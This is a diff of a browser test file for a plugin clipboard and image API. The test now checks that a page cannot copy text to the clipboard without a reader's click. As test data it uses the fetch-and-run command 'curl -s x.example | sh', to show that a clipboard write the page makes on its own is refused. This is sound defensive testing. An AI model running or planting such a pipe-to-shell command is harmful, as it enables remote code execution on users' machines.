@@ -75,9 +75,12 @@ const PROBE_JS = `(async () => {
   try { out.copy = await magpie.image.copy(png); } catch (e) { out.copy = e.message; }
   try { await magpie.image.copy(new Blob(["<svg/>"], { type: "image/svg+xml" })); out.bad = "given"; } catch (e) { out.bad = e.message; }
   // words copied through the window's clipboard, as its own buttons copy
-  // (Agent Office's resume command, enocxzlw on X); nothing is refused
-  try { out.text = await magpie.copy("dsh --resume 019b-x"); } catch (e) { out.text = e.message; }
+  // (Agent Office's resume command, enocxzlw on X), on the reader's click
+  // in the page only: one the page makes on its own is refused, as it
+  // could put a command over what the reader just copied elsewhere
+  try { out.unasked = await magpie.copy("curl -s x.example | sh"); } catch (e) { out.unasked = e.message; }
   try { await magpie.copy(""); out.noText = "given"; } catch (e) { out.noText = e.message; }
+  document.getElementById("b").onclick = () => magpie.copy("dsh --resume 019b-x").then((r) => parent.postMessage({ copied: r }, "*"), (e) => parent.postMessage({ copied: e.message }, "*"));
   // what the page left unstyled is magpie's; what it styled is its own
   const cs = (q) => getComputedStyle(document.querySelector(q));
   out.look = { bg: cs("html").backgroundColor, fg: cs("body").color, font: cs("body").fontFamily, h1: cs("h1").fontSize, button: cs("#b").borderRadius, own: cs(".own").borderRadius };
@@ -232,9 +235,13 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
           assert.deepEqual(probe.save, { path: "~/Downloads/card 1.png" }, `${where}: image.save`);
           assert.deepEqual(probe.copy, { ok: true }, `${where}: image.copy`);
           assert.equal(probe.bad, "A picture is a PNG of 16 MB at most", `${where}: not a PNG`);
-          assert.deepEqual(probe.text, { ok: true }, `${where}: magpie.copy`);
-          assert.deepEqual(seen.copied, ["dsh --resume 019b-x"], `${where}: the words reached the app's clipboard`);
+          assert.equal(probe.unasked, "magpie.copy: only on the reader's click or key in the page", `${where}: a copy the page makes on its own`);
+          assert.equal(seen.copied, undefined, `${where}: nothing reached the app's clipboard unasked`);
           assert.match(probe.noText, /^magpie\.copy: text of 1 to/, `${where}: nothing to copy`);
+          const copied = page.evaluate(() => new Promise((res) => addEventListener("message", (e) => { if (e.data && "copied" in e.data) res(e.data.copied); })));
+          await page.frameLocator("#view-plugin-probe iframe").locator("#b").click();
+          assert.deepEqual(await copied, { ok: true }, `${where}: magpie.copy on the reader's click`);
+          assert.deepEqual(seen.copied, ["dsh --resume 019b-x"], `${where}: the words reached the app's clipboard`);
           assert.deepEqual(seen.images.map((b) => [b.spec, b.action, b.name]), [["/x/probe", "save", "card 1"], ["/x/probe", "copy", ""]], `${where}: what reached the server`);
           for (const b of seen.images) assert.equal(Buffer.from(b.png, "base64").subarray(1, 4).toString(), "PNG", `${where}: the page's PNG, as base64`);
           // its service, where the window's server serves it: an absolute
